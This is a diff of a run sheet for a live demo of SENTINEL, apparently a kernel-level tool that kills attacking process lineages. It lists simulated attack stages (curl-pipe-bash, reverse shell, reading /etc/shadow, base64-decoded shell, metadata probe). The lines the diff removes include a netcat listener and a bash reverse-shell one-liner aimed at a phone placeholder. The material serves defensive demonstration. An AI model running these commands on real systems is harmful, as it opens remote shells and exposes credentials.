@@ -1,116 +1,116 @@
-# Sentinel Live Demo — Run Sheet
+# SENTINEL live demo — run sheet
 
-The pitch in 8 minutes. Terminal on the left, dashboard on the right (or dashboard on the projector, terminal on your laptop).
+A ~8-minute walkthrough: install, get attacked, watch SENTINEL kill the lineage.
 
----
+## Pre-flight (the night before)
 
-## Pre-flight (do this the night before)
-
-On the Arch machine:
+On the host where SENTINEL is installed (repo checked out alongside; this runbook
+assumes `~/sentinel`):
 
 ```bash
-# 1. Dependencies (Arch)
-sudo pacman -Sy --needed python python-pip bcc python-bcc clang llvm linux-headers rsync curl git
-
-# 2. Get the project on the machine
-rsync -avz --exclude '.venv' --exclude '__pycache__' --exclude 'dist' \
-      <this-repo>/ user@arch:/opt/sentinel-src/
-#    — or: scp the release tarball and untar it
-
-# 3. Install (creates sentinel user, venv, systemd services)
-cd /opt/sentinel-src && sudo ./install.sh
-
-# 4. Confirm both services + first BPF compile
 systemctl status sentinel-hub sentinel-agent
-#    NOTE: the agent compiles the eBPF program on first start — allow ~30s
-journalctl -u sentinel-agent -n 20   # look for "Sentinel agent operational"
 
-# 5. Fire the dashboard full-screen on the projector
-firefox http://localhost:5000    # or chromium --start-fullscreen
+# The installer prints the dashboard URL and the admin password once.
+xdg-open http://127.0.0.1:5000
 ```
 
-**Sanity test (quiet room, before the audience):** run `sudo /opt/sentinel-src/demo/attack.sh` once. Every stage should land in the dashboard. If a stage doesn't appear, see *Recovery* below.
+**Use enforce mode for the demo.** Pick **Enforce** in the install wizard, or
+flip the header pill from **Learn** to **Enforce** before Act 2. In learn mode
+the events still appear — and the agent logs `WOULD KILL` — but nothing is
+actually killed.
 
-**Zero the room:** the dashboard starting empty is part of the story. Don't pre-inject demo data. If you did test earlier: restart the hub to clear it — `sudo systemctl restart sentinel-hub` — and delete `/var/lib/sentinel/lineage_db.json` first for a fully clean slate.
+**Sanity test (quiet room):** run `sudo ./demo/attack.sh` once. Every stage
+should land in the dashboard. If a stage does not appear, see *Recovery* below.
+
+**Zero the room:** the demo is better from an empty feed. Restart the hub and
+clear `/var/lib/sentinel/sentinel.db` if you want a clean slate (stop the hub
+first; it recreates the DB on start).
 
 ---
 
 ## The 8 minutes
 
 ### Act 1 — Install live (2:00)
-Point at a root shell. Show how boring this is:
 
-> "Brand-new server. One tarball, one command."
+> "Brand-new server. One shell script, one host."
 
 ```bash
+git clone https://github.com/SWITCHER-X/sentinel.git
+cd sentinel
 sudo ./install.sh
 ```
 
-> "That created a locked-down service user, a venv, two systemd units, and a hardened config. The hub is already serving the dashboard — same origin, no separate frontend."
+Point at the installer output: it creates a dedicated service user, a Python
+venv, systemd units for the hub and the eBPF agent, checks kernel features
+(BTF, tracefs, BPF LSM), and prints the dashboard URL and admin password once.
 
-Open the dashboard. **It's empty.**
+Open the dashboard. It starts empty.
 
-> "No alerts. That's what a clean server looks like. Security tools that show you a screen full of red on install are training you to ignore them."
+> "No alerts. That is what a clean server looks like."
 
 ### Act 2 — The breach (2:30)
+
 Split screen: dashboard left, root shell right. Run:
 
 ```bash
-sudo /opt/sentinel-src/demo/attack.sh
+sudo ./demo/attack.sh
 ```
 
-Narrate each stage as you press ENTER:
+Each stage pauses for ENTER. Narrate:
 
-- **Stage 1 (curl | bash):** *"The single most common attack pattern on the internet — paste this one-liner. Watch the download process die before the payload arrives."* → CRITICAL badge appears.
-- **Stage 2 (reverse shell):** *"The classic. Traditional AV needs a signature for your specific reverse-shell binary. We killed it because a shell asked to open a raw TCP connection — ancestry, not appearance."*
-- **Stage 3 (shadow):** *"Credential access — killed before the file contents land anywhere."*
-- **Stage 4 (base64):** *"Obfuscated payload. Encoding is decoration; lineage doesn't care."*
-- **Stage 5 (DNS):** *"Not everything should be killed. This one's an ALERT — analysts triage, the tool doesn't shoot first on low confidence."*
+- **Stage 1 (curl | bash):** rule `2001`, KILL. The download pipeline dies.
+- **Stage 2 (reverse shell):** rules `1002` / `1003`, KILL. A shell trying to
+  open a raw TCP connection.
+- **Stage 3 (`cat /etc/shadow`):** rule `3001`, KILL.
+- **Stage 4 (base64 decode → shell):** rule `2004`, KILL. Obfuscation is
+  decoration; lineage doesn't care.
+- **Stage 5 (cloud metadata probe):** rule `6004`, **ALERT** — not everything
+  is killed. Analysts triage; low-confidence signals don't shoot first.
 
-### Act 3 — The kill-switch (2:00)
-On the dashboard: click the reverse-shell lineage in the sidebar. Detail panel opens.
+### Act 3 — The kill switch (2:00)
 
-> "Here's the family: every process, every event, every MITRE technique — one tree."
+On the dashboard, click the reverse-shell lineage in the left rail. The
+inspector opens: process tree, events, MITRE chips, rule ID.
 
-Then the punchline — **run Stage 2's attack again from the shell.** It dies instantly.
+> "Here is the family: every process, every event, every technique — one tree."
 
-> "I already blocked that lineage. That block lives in the kernel — every current AND future member of that family dies at exec, before its first instruction. The attacker can't respawn; they'd have to abandon the entire ancestry chain — which means abandoning the exploit path that got them in."
+Run Stage 2 again from the shell. It dies immediately.
+
+> "That block lives in the kernel. Every current and future member of this
+> lineage dies at exec — the attacker would have to abandon the entire
+> ancestry chain."
+
+Optionally press `I` to show the lineage graph and rule/pid/lineage columns.
 
 ### Act 4 — Close (1:30)
-Show `/metrics`:
 
-```bash
-curl -s http://127.0.0.1:5000/metrics | head -15
-```
-
-> "Prometheus-native, so this drops into the monitoring stack you already run. Self-hosted, air-gap capable, one tarball. Your servers, your control, your data."
+Show the event feed and the **Reports** button (auto-generated Markdown
+incident report for the threat lineage), then the **Admin** panel for roles,
+2FA, and sessions.
 
 Land the line:
 
-> *"Antivirus asks what a program looks like. Sentinel asks who its parents are — and kills the family from inside the kernel before it runs."*
+> "Antivirus asks what a program looks like. SENTINEL asks who its parents
+> are — and can kill the whole family from inside the kernel."
 
 ---
 
-## The phone-as-attacker variant (optional, +2 min, high drama)
+## Optional: phone-as-attacker (Termux)
 
-1. Phone (Termux): `pkg install nmap-ncat` → `nc -lvlp 4444` — **your phone is now the C2**
-2. Find the Arch box's IP: `ip -4 addr | grep inet`
-3. On the Arch box: `bash -i >& <PHONE_IP>/4444 2>&1`
-4. Your phone shows a live root shell from the "victim" — *let the audience see it*
-5. Sentinel kills it within seconds — the shell on your phone dies mid-keystroke
-
-> "That shell was connected to a device in this room. It's gone, and any respawn dies too."
+See [attacker-phone.md](attacker-phone.md). Phone and sensor host must share
+the same Wi-Fi network.
 
 ---
 
-## Recovery (if something whiffs on stage)
+## Recovery
 
 | Symptom | Fix |
-|---|---|
-| Stage produces no dashboard event | `journalctl -u sentinel-agent -n 30` — agent alive? BPF loaded? |
-| Agent loops/crashes on start | First BPF compile is slow — wait 30s; check `clang`/`bcc` installed |
-| Rules not matching | `curl -s localhost:5000/api/v1/rules \| jq '.rules \| length'` — should be ~74 |
-| Dashboard empty but attacks ran | Hub restarted mid-demo? Events are in-memory; re-run the stage |
-| Everything dead | `sudo systemctl restart sentinel-hub sentinel-agent` — full reset in 5s |
+| --- | --- |
+| Stage produces no dashboard event | `journalctl -u sentinel-agent -n 40` — agent running? BPF loaded? tracefs mounted? |
+| Events appear but nothing is killed | Console is in **Learn** mode — flip the header pill to **Enforce**. |
+| Agent loops on start | Check kernel BTF/tracefs and the agent journal; `make verify` tests the object build. |
+| Rules not matching | `python3 tools/validate_rules.py config/rules.yaml --strict`; check the rule ID in the feed. |
+| Everything dead | `sudo systemctl restart sentinel-hub sentinel-agent` |
 
-**Golden rule:** never apologize mid-demo. If a stage stalls, say *"let's look at why"*, run one journalctl command — debugging live is itself a demo of operational maturity.
+**Golden rule:** never apologize mid-demo. If a stage stalls, open the journal
+and debug live — operational debugging is itself a good demo.
